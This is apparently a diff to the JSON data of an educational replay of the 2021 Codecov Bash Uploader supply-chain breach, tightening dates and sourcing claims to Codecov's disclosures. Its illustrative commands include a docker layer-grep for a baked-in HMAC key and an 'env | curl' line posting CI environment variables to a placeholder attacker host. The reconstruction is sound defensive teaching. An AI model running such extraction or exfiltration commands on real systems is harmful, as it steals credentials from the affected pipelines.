@@ -11,8 +11,15 @@
     "label": "Codecov — Post-Mortem / Root Cause Analysis (April 2021)",
     "url": "https://about.codecov.io/apr-2021-post-mortem/"
   },
-  "disclaimer": "Educational reconstruction based on Codecov's published post-mortem and root cause analysis. This replay is event-counted rather than action-counted: the public record supports a sequence of events, not a per-step action tally. Dates come from the vendor's disclosure; the commands shown are representative illustrations of the documented techniques, not recovered artifacts.",
-  "summary": "This one runs backwards from most breaches: the victim organization was never the target. An attacker extracted a **credential that had been baked into a public Docker image**, used it to modify a script that thousands of CI pipelines download and execute on every build, and let those pipelines exfiltrate their own environment variables — AWS keys, deploy keys, API tokens, service-account credentials. The modification began **31 January 2021** and ran undetected until **1 April**, when a customer compared the script's checksum against the one published on GitHub and found they did not match. Every downstream organization was compromised by trusting a build tool. Press play, then switch to Defend mode.",
+  "figure": {
+    "value": "108",
+    "label": "windows of time the uploader was tampered with, 31 Jan to 1 Apr",
+    "sourceUrl": "https://about.codecov.io/security-update/",
+    "quote": "Between Jan 31 and Apr 1, there were 108 windows of time while the malicious Bash Uploader was affected.",
+    "locator": "\"Indicators of Compromise (IOCs)\" section"
+  },
+  "disclaimer": "Educational reconstruction based on Codecov's published post-mortem and root cause analysis, and its April 2021 security update. This replay is event-counted rather than action-counted: the public record supports a sequence of events, not a per-step action tally. Codecov's reports date the first alteration of the script (31 January 2021), its discovery and remediation (1 April) and the public disclosure (15 April). They do not date when the credential was found and extracted, so those steps are shown on 31 January, the first date the reports give. Times of day, and the dates of steps inside the 31 January to 1 April window, only space the replay out. The commands shown are representative illustrations of the documented techniques, not recovered artifacts.",
+  "summary": "This one runs backwards from most breaches: the victim organization was never the target. An attacker extracted a **credential that had been baked into a public Docker image**, used it to modify a script that customers' CI pipelines download and execute on every build, and let those pipelines exfiltrate their own environment variables, with whatever credentials, tokens, and keys they held. Codecov's [security update](https://about.codecov.io/security-update/) says the script was altered at intervals from **31 January 2021**, and it ran undetected until **1 April**, when a customer compared the script's checksum against the one published on GitHub and found they did not match. Every downstream organization was compromised by trusting a build tool. Press play, then switch to Defend mode.",
   "stages": [
     { "id": "stage-1", "name": "Poisoning the source", "note": "leaked credential to modified artifact" },
     { "id": "stage-2", "name": "Downstream harvest", "note": "CI pipelines exfiltrate their own secrets" }
@@ -30,8 +37,8 @@
     { "id": "service-account", "stageId": "stage-1", "group": "Vendor cloud (GCP)", "label": "Service-account credential", "sub": "write access to the artifact bucket" },
     { "id": "gcs-bucket", "stageId": "stage-1", "group": "Vendor cloud (GCP)", "label": "Artifact storage", "sub": "hosts the Bash Uploader script" },
     { "id": "bash-uploader", "stageId": "stage-1", "group": "Vendor distribution", "label": "Bash Uploader script", "sub": "curl | bash on every build" },
-    { "id": "customer-ci", "stageId": "stage-2", "group": "Downstream customers · CI", "label": "Customer CI pipelines", "sub": "thousands of builds executing the script" },
-    { "id": "ci-secrets", "stageId": "stage-2", "group": "Downstream customers · CI", "label": "CI environment", "sub": "AWS keys · deploy keys · API tokens" },
+    { "id": "customer-ci", "stageId": "stage-2", "group": "Downstream customers · CI", "label": "Customer CI pipelines", "sub": "builds that fetch and run the script" },
+    { "id": "ci-secrets", "stageId": "stage-2", "group": "Downstream customers · CI", "label": "CI environment", "sub": "credentials · tokens · keys" },
     { "id": "attacker-server", "stageId": "stage-2", "group": "Attacker infrastructure", "label": "Collection server", "sub": "receives exported environment" }
   ],
   "edges": [
@@ -44,21 +51,21 @@
   ],
   "events": [
     {
-      "id": "e01", "t": "2021-01-20T00:00:00Z", "phaseId": "recon", "stageId": "stage-1",
+      "id": "e01", "t": "2021-01-31T00:00:00Z", "phaseId": "recon", "stageId": "stage-1",
       "title": "Inspecting a published container image", "blastRadius": "public registry", "ignites": ["public-image"],
       "detail": "Container images are public artifacts with inspectable layer history. Anything present when a layer was built stays in that layer — deleting a file in a later step does not remove it from the image.",
       "commands": ["docker pull <vendor>/<image>:<tag>", "docker history --no-trunc <vendor>/<image>:<tag>"]
     },
     {
-      "id": "e02", "t": "2021-01-25T00:00:00Z", "phaseId": "cred-access", "stageId": "stage-1",
+      "id": "e02", "t": "2021-01-31T01:00:00Z", "phaseId": "cred-access", "stageId": "stage-1",
       "title": "Extracting the baked-in credential", "blastRadius": "vendor cloud", "ignites": ["service-account"],
       "detail": "Codecov's root cause analysis attributes initial access to an error in their Docker image creation process, which allowed extraction of an HMAC key for a service account from a public image.",
       "commands": ["docker save <image> | tar -xO | grep -aoE 'hmac[_-]?key[^\\\"]*'", "# service-account credential recovered from a layer"]
     },
     {
-      "id": "e03", "t": "2021-01-31T00:00:00Z", "phaseId": "supply-chain", "stageId": "stage-1",
+      "id": "e03", "t": "2021-01-31T02:00:00Z", "phaseId": "supply-chain", "stageId": "stage-1",
       "title": "The distributed script is modified", "blastRadius": "vendor distribution", "ignites": ["gcs-bucket", "bash-uploader"],
-      "detail": "The key grants write access to the Google Cloud Storage location serving the Bash Uploader. Beginning 31 January 2021 the script is periodically modified — the artifact millions of builds fetch is now attacker-controlled, while the copy on GitHub remains clean.",
+      "detail": "The key grants write access to the Google Cloud Storage location serving the Bash Uploader. Beginning 31 January 2021 the script is periodically modified — the artifact customers' builds fetch is now attacker-controlled, while the copy on GitHub remains clean.",
       "commands": ["# authenticate with the recovered service-account key", "# overwrite the hosted uploader with a modified copy"]
     },
     {
@@ -70,7 +77,7 @@
     {
       "id": "e05", "t": "2021-02-01T01:00:00Z", "phaseId": "exfil", "stageId": "stage-2",
       "title": "Environment variables exported to the attacker", "blastRadius": "downstream credentials", "ignites": ["attacker-server"],
-      "detail": "The modification sends the CI environment to an attacker-controlled host. Codecov advised that exfiltrated information could include AWS IAM keys, deploy keys, API keys, service accounts, passwords, and authentication tokens — the keys to every system those pipelines could reach.",
+      "detail": "The modification sends the CI environment to an attacker-controlled host. Codecov's security update says this could include any credentials, tokens, or keys passed through the CI runner, and the git remote URL of the repository — the keys to every system those pipelines could reach.",
       "commands": ["env | curl -X POST --data-binary @- https://<attacker-host>/", "# repeated on every build, for two months"]
     },
     {
@@ -82,13 +89,13 @@
     {
       "id": "e07", "t": "2021-04-01T00:00:00Z", "phaseId": "detection", "stageId": "stage-2",
       "title": "A customer checks the checksum", "blastRadius": "vendor distribution",
-      "detail": "On 1 April 2021 a customer performing SHASUM verification notices that the SHA256 of the downloaded uploader does not match the value published on GitHub. Detection comes from a downstream user doing integrity checking the ecosystem had treated as optional.",
+      "detail": "On 1 April 2021 a customer performing SHASUM verification notices that the SHA256 of the downloaded uploader does not match the value published on GitHub. Codecov secures and remediates the script the same day. Detection comes from a downstream user doing integrity checking the ecosystem had treated as optional.",
       "commands": ["curl -s https://<vendor>/bash -o uploader.sh", "shasum -a 256 uploader.sh   # != the value published on GitHub"]
     },
     {
       "id": "e08", "t": "2021-04-15T00:00:00Z", "phaseId": "detection", "stageId": "stage-2",
       "title": "Disclosure and mass credential rotation", "blastRadius": "downstream credentials",
-      "detail": "Codecov remediates the script and discloses publicly in mid-April. Every affected organization has to treat all secrets exposed to its CI environment as compromised and rotate them — several publicly confirmed downstream impact.",
+      "detail": "Codecov discloses publicly on 15 April and emails affected users. It advises anyone who used the uploaders between 31 January and 1 April without a checksum check to re-roll all of their credentials: every secret exposed to a CI environment has to be treated as compromised.",
       "commands": ["# rotate every credential reachable from CI", "# audit for unauthorized use of exposed keys"]
     }
   ],
